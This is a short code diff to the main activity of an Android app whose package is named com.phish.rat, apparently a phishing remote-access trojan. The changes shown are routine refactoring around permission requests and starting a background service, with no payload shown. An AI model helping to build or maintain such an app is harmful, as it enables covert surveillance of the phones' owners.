@@ -1,6 +1,7 @@
 package com.phish.rat;
 
 import android.Manifest;
+import android.app.Activity;
 import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.os.Build;
@@ -9,11 +10,10 @@ import android.os.Handler;
 import android.widget.TextView;
 import android.widget.Toast;
 
-import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
 
-public class MainActivity extends AppCompatActivity {
+public class MainActivity extends Activity {
     private static final int PERM_REQ = 101;
 
     @Override
@@ -62,7 +62,6 @@ public class MainActivity extends AppCompatActivity {
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERM_REQ) {
             boolean ok = true;
             for (int r : grantResults) {
@@ -82,8 +81,7 @@ public class MainActivity extends AppCompatActivity {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(intent);
         } else {
-            Context ctx = this;
-            ctx.startService(intent);
+            startService(intent);
         }
 
         new Handler().postDelayed(() -> {
